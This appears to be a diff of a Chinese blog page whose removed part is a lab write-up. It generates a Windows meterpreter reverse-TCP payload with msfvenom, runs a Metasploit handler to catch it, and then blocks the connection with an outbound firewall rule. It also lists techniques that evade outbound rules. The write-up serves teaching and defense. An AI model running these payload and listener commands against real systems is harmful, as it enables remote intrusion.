-<p>使用<code>msfvenom</code>生成针对 Windows 系统的反向连接载荷</p>
-<p>msfvenom -p windows&#x2F;meterpreter&#x2F;reverse_tcp LHOST&#x3D;192.168.160.156 LPORT&#x3D;5555 -f exe -o dd.exe</p>
-<p><img src="/../png/oppsite/4.png" alt="1"></p>
-<p>生成结果：输出可执行文件dd.exe（大小 7168 字节），保存于 Kali 本地</p>
-<p><img src="/../png/oppsite/5.png" alt="1"></p>
-<p>将生成的<code>dd.exe</code>传输至目标 Windows 7 主机。</p>
-<p><img src="/../png/oppsite/6.png" alt="1"></p>
-<ul>
-<li>在 Metasploit 中加载<code>exploit/multi/handler</code>模块，用show options显示参数</li>
-</ul>
-<p><img src="/../png/oppsite/7.png" alt="1"></p>
-<ul>
-<li>配置对应的 payload 及参数：<ul>
-<li>设置 payload 为<code>windows/x64/meterpreter/reverse_tcp</code>。</li>
-<li>指定攻击机 IP（<code>set LHOST 192.168.160.156</code>）和监听端口（<code>set LPORT 5555</code>），与生成 payload 时的参数保持一致。</li>
-</ul>
-</li>
-</ul>
-<p><img src="/../png/oppsite/8.png" alt="8"></p>
-<p>在 Kali 中执行run启动监听后，显示 “Started reverse TCP handler on 192.168.160.156:5555”，等待目标连接</p>
-<p>在目标机上执行dd文件。</p>
-<p><img src="/../png/oppsite/9.png" alt="9"></p>
-<h1 id="对目标windows主机进行安全加固"><a href="#对目标windows主机进行安全加固" class="headerlink" title="对目标windows主机进行安全加固"></a>对目标windows主机进行安全加固</h1><p>Windows 7 防火墙出站规则配置<br>打开防火墙高级设置：通过 “控制面板→系统和安全→Windows 防火墙→高级设置” 进入 “高级安全 Windows 防火墙” 界面，可见防火墙在域、专用、公用配置文件中均已启用，默认阻止不匹配规则的入站连接，允许不匹配规则的出站连接。</p>
-<p><img src="/../png/oppsite/10.png" alt="10"></p>
-<p><strong>新建出站规则</strong>：</p>
-<ul>
-<li><strong>规则类型</strong>：选择 “端口”（针对 TCP&#x2F;UDP 端口进行控制）。</li>
-</ul>
-<p><img src="/../png/oppsite/11.png" alt="11"></p>
-<p>协议和端口：指定协议为 “TCP”，目标为 “特定远程端口”，填入端口号 “5555”（需阻止的出站端口）</p>
-<p><img src="/../png/oppsite/12.png" alt="12"></p>
-<p><strong>操作</strong>：选择 “阻止连接”（当匹配规则时阻止该端口的出站流量）</p>
-<p><img src="/../png/oppsite/13.png" alt="13"></p>
-<p>配置文件：勾选 “域”“专用”“公用”，确保规则在所有网络环境中生效</p>
-<p><img src="/../png/oppsite/14.png" alt="13"></p>
-<p>命名规则：创建名为 “no 5555” 的规则，最终在 “出站规则” 列表中可见该规则已启用</p>
-<p><img src="/../png/oppsite/15.png" alt="13"></p>
-<p>最终使用kali监听，发现即使靶机点开dd.exe文件，攻击机也无法建立连接</p>
-<p><img src="/../png/oppsite/16.png" alt="13"></p>
-<h2 id="问题一-在真实的渗透测试中，什么场景下更适合使用反向-she11-什么场景下更适合使用正向-she11"><a href="#问题一-在真实的渗透测试中，什么场景下更适合使用反向-she11-什么场景下更适合使用正向-she11" class="headerlink" title="问题一 在真实的渗透测试中，什么场景下更适合使用反向 she11?什么场景下更适合使用正向 she11?"></a>问题一 在真实的渗透测试中，什么场景下更适合使用反向 she11?什么场景下更适合使用正向 she11?</h2><ol>
-<li><p>反向 Shell 更适合的场景<br> 目标机在内网，攻击机在公网：<br> 目标机处于企业内网（无公网 IP），攻击机有公网 IP。此时目标机可主动发起连接穿透内网边界（如路由器 NAT），而攻击机无法直接访问内网目标机的端口，反向连接成为唯一可行方式。<br> 目标机出站流量限制宽松：<br> 目标机防火墙默认允许大部分出站端口（如 80、443、8080 等），但严格限制入站连接（如禁止外部主动访问目标机的 1024 以下端口）。反向 Shell 利用目标机的出站权限绕过入站限制。<br> 目标机位于多层防火墙后：<br> 若目标机被多层防火墙隔离，入站流量需层层穿透规则，而出站流量可能仅受外层防火墙限制，反向连接更易成功。<br> 攻击机 IP 动态变化：<br> 攻击机使用动态 IP（如家用宽带），正向连接需频繁更新目标机的连接配置，而反向 Shell 中目标机可通过域名解析等方式动态连接攻击机。‘</p>
-</li>
-<li><p>正向 Shell 更适合的场景<br> 攻击机与目标机在同一内网：<br> 例如攻击机已突破内网边界（如通过跳板机），可直接访问目标机的 IP 和端口，无需依赖目标机主动连接。<br> 目标机入站端口开放且可控：<br> 目标机因业务需求开放特定端口（如 Web 服务的 8080 端口），可将正向 Shell 绑定到该端口，利用合法端口隐蔽传输。<br> 目标机出站流量严格限制：<br> 目标机防火墙禁止大部分出站连接（如仅允许访问特定服务器），反向 Shell 无法建立，而攻击机可主动连接目标机开放的入站端口。</p>
-</li>
-</ol>
-<h2 id="问题二-仅通过配置出站规则，能否有效防御所有反向连接-为什么"><a href="#问题二-仅通过配置出站规则，能否有效防御所有反向连接-为什么" class="headerlink" title="问题二 仅通过配置出站规则，能否有效防御所有反向连接?为什么?"></a>问题二 仅通过配置出站规则，能否有效防御所有反向连接?为什么?</h2><ol>
-<li><p>端口级黑名单无法覆盖 80&#x2F;443&#x2F;53 等必开端口；</p>
-</li>
-<li><p>进程级黑名单可轻易被白名单进程（powershell、certutil、rundll32）绕过；</p>
-</li>
-<li><p>域名前置、CDN C2、DNS&#x2F;ICMP 隧道让流量看似正常通信；</p>
-</li>
-<li><p>内存无文件加载（Reflective DLL、Shellcode Injection）使规则无进程可匹配 </p>
-<p>。</p>
-</li>
-</ol>
-<hr>
-<h2 id="问题三-除了基于端口的防火墙规则，还有哪些更高级的加固手段可以防御此类攻击"><a href="#问题三-除了基于端口的防火墙规则，还有哪些更高级的加固手段可以防御此类攻击" class="headerlink" title="问题三 除了基于端口的防火墙规则，还有哪些更高级的加固手段可以防御此类攻击?"></a>问题三 除了基于端口的防火墙规则，还有哪些更高级的加固手段可以防御此类攻击?</h2><p>  <strong>应用程序白名单（Application Whitelisting）</strong></p>
-<ul>
-<li><p>仅允许经认证的可执行程序（如通过数字签名、哈希校验）运行，阻止攻击者上传的恶意 Shell 程序（如<code>reverse_shell.exe</code>）执行，从源头阻断攻击链</p>
-</li>
-<li><p><strong>网络行为分析与异常检测</strong></p>
-<p>通过 IDS&#x2F;IPS（如 Snort、Suricata）或 EDR（终端检测与响应）工具监控异常网络行为：</p>
-<p><strong>进程权限限制与隔离</strong></p>
-<p>遵循 “最小权限原则”：普通用户进程仅拥有基础网络权限，禁止敏感操作（如修改系统配置、创建反向连接）；关键服务运行在独立低权限账户下，即使被入侵也难以横向扩散。</p>
-<p>禁用危险协议与端口<br>关闭不必要的协议（如 ICMP、Telnet）和端口，限制进程的网络访问能力</p>
-</li>
-</ul>
-
-      
-    </div>
-
-    
-    
-    
-
-    <footer class="post-footer">
-        <div class="post-eof"></div>
-      
-    </footer>
-  </article>
-</div>
-
-
-
-
-
-</div>
-  </main>
-
-  <footer class="footer">
-    <div class="footer-inner">
-
-  <div class="copyright">
-    &copy; 2025 – 
-    <span itemprop="copyrightYear">2026</span>
-    <span class="with-love">
-      <i class=""></i>
-    </span>
-    <span class="author" itemprop="copyrightHolder">ovoxin</span>
-  </div>
-<div class="wordcount">
-  <span class="post-meta-item">
-    <span class="post-meta-item-icon">
-      <i class="fa fa-chart-line"></i>
-    </span>
-    <span title="站点总字数">4k</span>
-  </span>
-  <span class="post-meta-item">
-    <span class="post-meta-item-icon">
-      <i class="fa fa-coffee"></i>
-    </span>
-    <span title="站点阅读时长">4 分钟</span>
-  </span>
-</div>
-
-    </div>
-  </footer>
-
-  
-  <div class="toggle sidebar-toggle" role="button">
-    <span class="toggle-line"></span>
-    <span class="toggle-line"></span>
-    <span class="toggle-line"></span>
-  </div>
-  <div class="sidebar-dimmer"></div>
-  <div class="back-to-top" role="button" aria-label="返回顶部">
-    <i class="fa fa-arrow-up fa-lg"></i>
-    <span>0%</span>
-  </div>
-  <div class="reading-progress-bar"></div>
-  <a role="button" class="book-mark-link book-mark-link-fixed"></a>
-
-<noscript>
-  <div class="noscript-warning">Theme NexT works best with JavaScript enabled</div>
-</noscript>
-
-</body>
-</html>
+    </ul>
+  </div><div class="card-widget card-webinfo"><div class="item-headline"><i class="fas fa-chart-line"></i><span>网站信息</span></div><div class="webinfo"><div class="webinfo-item"><div class="item-name">文章数目 :</div><div class="item-count">2</div></div><div class="webinfo-item"><div class="item-name">本站访客数 :</div><div class="item-count" id="busuanzi_value_site_uv"><i class="fa-solid fa-spinner fa-spin"></i></div></div><div class="webinfo-item"><div class="item-name">本站总浏览量 :</div><div class="item-count" id="busuanzi_value_site_pv"><i class="fa-solid fa-spinner fa-spin"></i></div></div><div class="webinfo-item"><div class="item-name">最后更新时间 :</div><div class="item-count" id="last-push-date" data-lastPushDate="2026-08-12T05:53:07.384Z"><i class="fa-solid fa-spinner fa-spin"></i></div></div></div></div></div></div></main><footer id="footer"><div class="footer-other"><div class="footer-copyright"><span class="copyright">&copy;&nbsp;2025 - 2026 By ovoxin</span><span class="framework-info"><span>框架 </span><a target="_blank" rel="noopener" href="https://hexo.io">Hexo 8.1.0</a><span class="footer-separator">|</span><span>主题 </span><a target="_blank" rel="noopener" href="https://github.com/jerryc127/hexo-theme-butterfly">Butterfly 5.7.0</a></span></div></div></footer></div><div id="rightside"><div id="rightside-config-hide"><button id="darkmode" type="button" title="日间和夜间模式切换"><i class="fas fa-adjust"></i></button><button id="hide-aside-btn" type="button" title="单栏和双栏切换"><i class="fas fa-arrows-alt-h"></i></button></div><div id="rightside-config-show"><button id="rightside-config" type="button" title="设置"><i class="fas fa-cog fa-spin"></i></button><button id="go-up" type="button" title="回到顶部"><span class="scroll-percent"></span><i class="fas fa-arrow-up"></i></button></div></div><div><script src="/js/utils.js?v=5.7.0"></script><script src="/js/main.js?v=5.7.0"></script><div class="js-pjax"></div><script async data-pjax src="//busuanzi.ibruce.info/busuanzi/2.3/busuanzi.pure.mini.js"></script></div></body></html>
